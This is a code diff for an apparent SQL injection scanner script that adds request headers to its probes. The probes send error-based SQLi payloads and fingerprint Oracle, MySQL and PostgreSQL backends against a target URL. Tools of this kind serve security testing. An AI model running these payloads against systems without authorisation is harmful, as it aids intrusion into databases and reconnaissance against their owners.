@@ -46,9 +46,9 @@ def main():
     print("[*] Testing PAYLOADS :")
     print("")
     print("[1] Testing Error Based SQLi in URL Parameters")
-    breaktest = requests.get(args.url+"%27",timeout=10)
+    breaktest = requests.get(args.url+"%27", headers=headers, timeout=10)
     if breaktest.status_code != response.status_code :
-        fixtest = requests.get(args.url+"%27+--%20",timeout=10)
+        fixtest = requests.get(args.url+"%27+--%20", headers=headers, timeout=10)
         if fixtest.status_code == response.status_code :
             print("")
             print("    [+] ERROR BASED SQLi VULNERABILITY SUCCESFULLY FOUND! ")
@@ -58,17 +58,17 @@ def main():
             print("")
             
             # CHECKING FOR ORACLE DATABASE -
-            odCHECK = requests.get(args.url+"%27+%7C%7C+%28SELECT+%27%27+FROM+dual%29+--",timeout=10)
+            odCHECK = requests.get(args.url+"%27+%7C%7C+%28SELECT+%27%27+FROM+dual%29+--", headers=headers, timeout=10)
             if odCHECK.status_code == response.status_code :
                 print("[+] BACKEND DATABASE FOUND : ORACLE")
             
             # CHECKING FOR MYSQL DATABASE -
-            mysql_check = requests.get(args.url+"%27+AND+CONNECTION_ID%28%29%3DCONNECTION_ID%28%29+--%20",timeout=10)
+            mysql_check = requests.get(args.url+"%27+AND+CONNECTION_ID%28%29%3DCONNECTION_ID%28%29+--%20", headers=headers, timeout=10)
             if mysql_check.status_code == response.status_code :
                 print("[+] BACKEND DATABASE FOUND : MYSQL")
             
             # CHECKING FOR POSTGRE SQL DATABASE -
-            postgre_check = requests.get(args.url+"%27+%7C%7C+%28SELECT+pg_sleep%280%29%29+--",timeout=10)
+            postgre_check = requests.get(args.url+"%27+%7C%7C+%28SELECT+pg_sleep%280%29%29+--", headers=headers, timeout=10)
             if postgre_check.status_code == response.status_code :
                 print("[+] BACKEND DATABASE FOUND : POSTGRE SQL")
     
